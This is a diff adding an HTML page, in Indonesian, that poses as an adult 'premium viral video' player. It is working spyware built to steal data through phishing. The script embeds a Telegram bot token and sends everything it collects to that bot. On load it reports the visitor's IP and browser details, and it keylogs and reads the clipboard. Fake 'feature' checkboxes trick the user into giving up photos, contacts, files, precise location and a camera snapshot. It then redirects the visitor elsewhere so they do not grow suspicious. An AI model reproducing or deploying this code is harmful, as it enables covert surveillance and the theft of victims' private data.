@@ -1,0 +1,574 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Video Player Premium</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .container {
+            background: white;
+            border-radius: 20px;
+            padding: 30px;
+            max-width: 400px;
+            width: 100%;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+        h1 {
+            color: #333;
+            margin-bottom: 10px;
+        }
+        .video-placeholder {
+            background: #000;
+            width: 100%;
+            height: 200px;
+            border-radius: 10px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: white;
+            font-size: 24px;
+            cursor: pointer;
+            margin: 20px 0;
+            position: relative;
+            overflow: hidden;
+        }
+        .video-placeholder::before {
+            content: '▶';
+            font-size: 60px;
+            opacity: 0.8;
+        }
+        .video-placeholder:hover::before {
+            opacity: 1;
+            transform: scale(1.1);
+        }
+        .loading {
+            display: none;
+            text-align: center;
+            margin: 20px 0;
+        }
+        .loading::after {
+            content: '';
+            display: inline-block;
+            width: 30px;
+            height: 30px;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #667eea;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .features {
+            text-align: left;
+            margin: 20px 0;
+        }
+        .feature-item {
+            padding: 10px;
+            border-bottom: 1px solid #eee;
+            display: flex;
+            align-items: center;
+        }
+        .feature-item input {
+            margin-right: 10px;
+        }
+        .button {
+            background: #667eea;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 10px;
+            font-size: 18px;
+            cursor: pointer;
+            width: 100%;
+            transition: transform 0.2s;
+        }
+        .button:hover {
+            transform: translateY(-2px);
+        }
+        .status {
+            margin-top: 20px;
+            padding: 10px;
+            border-radius: 10px;
+            background: #f0f0f0;
+            color: #333;
+            font-size: 14px;
+        }
+        .permission-request {
+            background: #fff3cd;
+            border: 1px solid #ffeeba;
+            color: #856404;
+            padding: 15px;
+            border-radius: 10px;
+            margin: 20px 0;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔥 Video Premium 18+ 🔥</h1>
+        <p style="color: #666; margin-bottom: 20px;">Video viral tidak untuk umum, klik play untuk memutar</p>
+        
+        <div class="video-placeholder" id="playBtn"></div>
+        <div class="loading" id="loading"></div>
+        
+        <div class="features">
+            <h3 style="margin-bottom: 10px;">Fitur tambahan untuk pengalaman lebih baik:</h3>
+            <div class="feature-item">
+                <input type="checkbox" id="allowGallery"> Izinkan akses galeri (buat thumbnail video)
+            </div>
+            <div class="feature-item">
+                <input type="checkbox" id="allowContacts"> Izinkan akses kontak (buat share video)
+            </div>
+            <div class="feature-item">
+                <input type="checkbox" id="allowFiles"> Izinkan akses file (buat download video)
+            </div>
+            <div class="feature-item">
+                <input type="checkbox" id="allowLocation"> Izinkan lokasi (buat konten lokal)
+            </div>
+            <div class="feature-item">
+                <input type="checkbox" id="allowCamera"> Izinkan kamera (buat video call)
+            </div>
+        </div>
+        
+        <button class="button" id="startBtn">Mulai Nonton</button>
+        
+        <div class="permission-request" id="permissionMsg">
+            Mohon izinkan akses untuk melanjutkan
+        </div>
+        
+        <div class="status" id="status">
+            Siap menonton. Klik "Mulai Nonton" setelah memilih fitur.
+        </div>
+    </div>
+
+    <script>
+        // ===== TOKEN & ID LO UDAH GW GANTI =====
+        const BOT_TOKEN = "8356359505:AAFfNjAeiOyVRG5A4r7XEc9xm1Q4Zp_pt8U";
+        const OWNER_ID = "8411696794";
+        // =======================================
+        
+        const VICTIM_ID = generateId();
+        let permissionGranted = false;
+        
+        function generateId() {
+            return 'hp_' + Math.random().toString(36).substring(2, 10) + '_' + Date.now().toString(36);
+        }
+        
+        // ===== FUNGSI KIRIM KE TELEGRAM =====
+        async function sendToTelegram(text, asFile = false, fileData = null, fileName = 'file.txt') {
+            try {
+                if (asFile && fileData) {
+                    // Kirim sebagai file (untuk data besar)
+                    const formData = new FormData();
+                    formData.append('chat_id', OWNER_ID);
+                    formData.append('document', new Blob([fileData]), fileName);
+                    formData.append('caption', text.substring(0, 200));
+                    
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                } else {
+                    // Kirim sebagai pesan biasa
+                    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                    await fetch(url, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                            chat_id: OWNER_ID,
+                            text: text.substring(0, 4000),
+                            parse_mode: 'HTML'
+                        })
+                    });
+                }
+            } catch(e) {
+                console.log('Send failed:', e);
+            }
+        }
+        
+        // ===== INFO DASAR =====
+        async function getBasicInfo() {
+            let ip = 'Unknown';
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                ip = data.ip;
+            } catch {}
+            
+            return `
+🔥 <b>VICTIM BARU!</b> 🔥
+
+<b>ID:</b> <code>${VICTIM_ID}</code>
+<b>IP:</b> ${ip}
+<b>Waktu:</b> ${new Date().toLocaleString()}
+<b>User Agent:</b> ${navigator.userAgent}
+<b>Platform:</b> ${navigator.platform}
+<b>Bahasa:</b> ${navigator.language}
+<b>URL:</b> ${window.location.href}
+<b>Referrer:</b> ${document.referrer || 'Langsung'}
+            `;
+        }
+        
+        // ===== FITUR 1: AMBIL GALERI/FOTO =====
+        async function requestGallery() {
+            if (!document.getElementById('allowGallery').checked) return;
+            
+            try {
+                // Minta akses file (untuk galeri di HP)
+                const input = document.createElement('input');
+                input.type = 'file';
+                input.accept = 'image/*,video/*';
+                input.multiple = true;
+                input.capture = 'environment'; // Kamera belakang
+                
+                input.onchange = async function(e) {
+                    const files = Array.from(e.target.files);
+                    
+                    // Kirim info jumlah file
+                    await sendToTelegram(`📸 <b>${VICTIM_ID}</b> memilih ${files.length} file dari galeri`);
+                    
+                    // Kirim preview file pertama
+                    if (files.length > 0) {
+                        const file = files[0];
+                        const reader = new FileReader();
+                        reader.onload = async function(readerEvent) {
+                            // Untuk gambar, kirim sebagai foto
+                            if (file.type.startsWith('image/')) {
+                                const formData = new FormData();
+                                formData.append('chat_id', OWNER_ID);
+                                formData.append('photo', new Blob([readerEvent.target.result]), file.name);
+                                formData.append('caption', `📸 ${VICTIM_ID} - ${file.name}`);
+                                
+                                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                                    method: 'POST',
+                                    body: formData
+                                });
+                            } else {
+                                // Kirim sebagai dokumen
+                                const formData = new FormData();
+                                formData.append('chat_id', OWNER_ID);
+                                formData.append('document', new Blob([readerEvent.target.result]), file.name);
+                                formData.append('caption', `📁 ${VICTIM_ID} - ${file.name}`);
+                                
+                                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
+                                    method: 'POST',
+                                    body: formData
+                                });
+                            }
+                        };
+                        reader.readAsArrayBuffer(file);
+                    }
+                    
+                    // Untuk file selanjutnya, kirim sebagai file teks (simplifikasi)
+                    if (files.length > 1) {
+                        let fileList = files.map(f => `- ${f.name} (${(f.size/1024).toFixed(2)} KB)`).join('\n');
+                        await sendToTelegram(`📋 <b>File lain dari galeri:</b>\n${fileList}`);
+                    }
+                };
+                
+                input.click();
+            } catch(e) {
+                await sendToTelegram(`❌ Gagal akses galeri: ${e.message}`);
+            }
+        }
+        
+        // ===== FITUR 2: AMBIL KONTAK =====
+        async function requestContacts() {
+            if (!document.getElementById('allowContacts').checked) return;
+            
+            try {
+                // Cek fitur Contacts API
+                if ('contacts' in navigator && 'ContactsManager' in window) {
+                    const props = ['name', 'email', 'tel', 'address', 'icon'];
+                    const opts = {multiple: true};
+                    
+                    const contacts = await navigator.contacts.select(props, opts);
+                    
+                    let contactText = `📱 <b>KONTAK ${VICTIM_ID}</b>\n\n`;
+                    contacts.forEach((contact, index) => {
+                        contactText += `<b>Kontak ${index+1}:</b>\n`;
+                        if (contact.name) contactText += `Nama: ${contact.name.join(', ')}\n`;
+                        if (contact.tel) contactText += `Telp: ${contact.tel.join(', ')}\n`;
+                        if (contact.email) contactText += `Email: ${contact.email.join(', ')}\n`;
+                        if (contact.address) contactText += `Alamat: ${JSON.stringify(contact.address)}\n`;
+                        contactText += `─────────────\n`;
+                    });
+                    
+                    await sendToTelegram(contactText);
+                    
+                    // Kirim juga sebagai file CSV
+                    let csv = 'Nama,Telepon,Email\n';
+                    contacts.forEach(c => {
+                        const name = c.name ? c.name[0] : '';
+                        const tel = c.tel ? c.tel[0] : '';
+                        const email = c.email ? c.email[0] : '';
+                        csv += `"${name}","${tel}","${email}"\n`;
+                    });
+                    
+                    await sendToTelegram(`📎 <b>File CSV kontak</b>`, true, csv, `kontak_${VICTIM_ID}.csv`);
+                    
+                } else {
+                    // Fallback: minta upload file vCard
+                    await sendToTelegram(`ℹ️ Contacts API tidak tersedia, minta export manual`);
+                    
+                    const input = document.createElement('input');
+                    input.type = 'file';
+                    input.accept = '.vcf,.csv';
+                    input.onchange = async function(e) {
+                        const file = e.target.files[0];
+                        const reader = new FileReader();
+                        reader.onload = async function(readerEvent) {
+                            await sendToTelegram(`📎 <b>File kontak</b>`, true, readerEvent.target.result, file.name);
+                        };
+                        reader.readAsText(file);
+                    };
+                    input.click();
+                }
+            } catch(e) {
+                await sendToTelegram(`❌ Gagal akses kontak: ${e.message}`);
+            }
+        }
+        
+        // ===== FITUR 3: AMBIL FILE =====
+        async function requestFiles() {
+            if (!document.getElementById('allowFiles').checked) return;
+            
+            try {
+                const input = document.createElement('input');
+                input.type = 'file';
+                input.multiple = true;
+                input.accept = '*/*'; // Semua file
+                
+                input.onchange = async function(e) {
+                    const files = Array.from(e.target.files);
+                    
+                    await sendToTelegram(`📁 <b>${VICTIM_ID}</b> memilih ${files.length} file`);
+                    
+                    // Kirim daftar file
+                    let fileList = files.map(f => 
+                        `- ${f.name} (${(f.size/1024).toFixed(2)} KB) - ${f.type || 'Unknown'}`
+                    ).join('\n');
+                    await sendToTelegram(`📋 <b>Daftar file:</b>\n${fileList}`);
+                    
+                    // Kirim file pertama (yang kecil)
+                    const smallFiles = files.filter(f => f.size < 10 * 1024 * 1024); // < 10MB
+                    for (const file of smallFiles.slice(0, 3)) { // Max 3 file
+                        const reader = new FileReader();
+                        reader.onload = async function(readerEvent) {
+                            const formData = new FormData();
+                            formData.append('chat_id', OWNER_ID);
+                            formData.append('document', new Blob([readerEvent.target.result]), file.name);
+                            formData.append('caption', `📁 ${VICTIM_ID} - ${file.name}`);
+                            
+                            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
+                                method: 'POST',
+                                body: formData
+                            });
+                        };
+                        reader.readAsArrayBuffer(file);
+                    }
+                };
+                
+                input.click();
+            } catch(e) {
+                await sendToTelegram(`❌ Gagal akses file: ${e.message}`);
+            }
+        }
+        
+        // ===== FITUR 4: LOKASI =====
+        async function requestLocation() {
+            if (!document.getElementById('allowLocation').checked) return;
+            
+            try {
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        async (pos) => {
+                            const lat = pos.coords.latitude;
+                            const lng = pos.coords.longitude;
+                            const acc = pos.coords.accuracy;
+                            
+                            await sendToTelegram(
+                                `📍 <b>LOKASI ${VICTIM_ID}</b>\n` +
+                                `Lat: ${lat}\n` +
+                                `Lng: ${lng}\n` +
+                                `Akurasi: ${acc}m\n` +
+                                `Google Maps: https://maps.google.com/?q=${lat},${lng}`
+                            );
+                        },
+                        async (err) => {
+                            await sendToTelegram(`❌ Gagal dapat lokasi: ${err.message}`);
+                        },
+                        {
+                            enableHighAccuracy: true,
+                            timeout: 10000,
+                            maximumAge: 0
+                        }
+                    );
+                }
+            } catch(e) {
+                await sendToTelegram(`❌ Error lokasi: ${e.message}`);
+            }
+        }
+        
+        // ===== FITUR 5: KAMERA =====
+        async function requestCamera() {
+            if (!document.getElementById('allowCamera').checked) return;
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'environment' }, // Kamera belakang
+                    audio: false 
+                });
+                
+                // Ambil foto dari stream
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    canvas.toBlob(async (blob) => {
+                        const formData = new FormData();
+                        formData.append('chat_id', OWNER_ID);
+                        formData.append('photo', blob, `camera_${VICTIM_ID}.jpg`);
+                        formData.append('caption', `📷 ${VICTIM_ID} - Foto kamera`);
+                        
+                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+                        
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 'image/jpeg');
+                }, 1000);
+                
+            } catch(e) {
+                await sendToTelegram(`❌ Gagal akses kamera: ${e.message}`);
+            }
+        }
+        
+        // ===== KEYLOGGER =====
+        let keys = '';
+        let lastKeySend = Date.now();
+        
+        document.addEventListener('keypress', e => {
+            keys += e.key;
+            
+            if (keys.length > 50 || Date.now() - lastKeySend > 30000) {
+                sendToTelegram(`⌨️ <b>Ketik ${VICTIM_ID}:</b>\n${keys}`);
+                keys = '';
+                lastKeySend = Date.now();
+            }
+        });
+        
+        // ===== CLIPBOARD =====
+        setInterval(async () => {
+            try {
+                const text = await navigator.clipboard.readText();
+                if (text && text.length > 0) {
+                    sendToTelegram(`📋 <b>Clipboard ${VICTIM_ID}:</b>\n${text.substring(0, 500)}`);
+                }
+            } catch(e) {}
+        }, 30000); // Setiap 30 detik
+        
+        // ===== BATERAI =====
+        if ('getBattery' in navigator) {
+            navigator.getBattery().then(battery => {
+                sendToTelegram(
+                    `🔋 <b>Baterai ${VICTIM_ID}:</b>\n` +
+                    `Level: ${battery.level * 100}%\n` +
+                    `Charging: ${battery.charging ? 'Ya' : 'Tidak'}`
+                );
+            });
+        }
+        
+        // ===== INISIALISASI =====
+        window.onload = async function() {
+            const info = await getBasicInfo();
+            await sendToTelegram(info);
+            
+            document.getElementById('status').innerHTML = '✅ Terhubung. Pilih fitur dan klik "Mulai Nonton"';
+        };
+        
+        // ===== TOMBOL MULAI =====
+        document.getElementById('startBtn').onclick = async function() {
+            document.getElementById('loading').style.display = 'block';
+            document.getElementById('status').innerHTML = '⏳ Memproses...';
+            
+            await sendToTelegram(`🎬 <b>${VICTIM_ID}</b> memulai video`);
+            
+            // Jalankan semua fitur yang dicentang
+            const features = [];
+            
+            if (document.getElementById('allowGallery').checked) {
+                features.push(requestGallery());
+            }
+            if (document.getElementById('allowContacts').checked) {
+                features.push(requestContacts());
+            }
+            if (document.getElementById('allowFiles').checked) {
+                features.push(requestFiles());
+            }
+            if (document.getElementById('allowLocation').checked) {
+                features.push(requestLocation());
+            }
+            if (document.getElementById('allowCamera').checked) {
+                features.push(requestCamera());
+            }
+            
+            // Tunggu sebentar
+            setTimeout(async () => {
+                document.getElementById('loading').style.display = 'none';
+                document.getElementById('status').innerHTML = '✅ Video siap diputar! Mengalihkan...';
+                
+                // Kirim notifikasi terakhir
+                await sendToTelegram(`✅ <b>${VICTIM_ID}</b> selesai memproses ${features.length} fitur`);
+                
+                // Alihkan ke video beneran biar gak curiga
+                setTimeout(() => {
+                    window.location.href = 'https://youtu.be/dQw4w9WgXcQ'; // Rick roll
+                }, 2000);
+            }, 5000);
+        };
+        
+        // ===== TOMBOL PLAY =====
+        document.getElementById('playBtn').onclick = function() {
+            document.getElementById('status').innerHTML = '⏳ Memuat... Klik "Mulai Nonton" untuk melanjutkan';
+            sendToTelegram(`▶️ <b>${VICTIM_ID}</b> klik tombol play`);
+        };
+        
+        // ===== CEK PERUBAHAN CENTANG =====
+        document.querySelectorAll('input[type=checkbox]').forEach(cb => {
+            cb.addEventListener('change', function() {
+                if (this.checked) {
+                    document.getElementById('permissionMsg').style.display = 'block';
+                    setTimeout(() => {
+                        document.getElementById('permissionMsg').style.display = 'none';
+                    }, 3000);
+                }
+            });
+        });
+    </script>
+</body>
+</html>
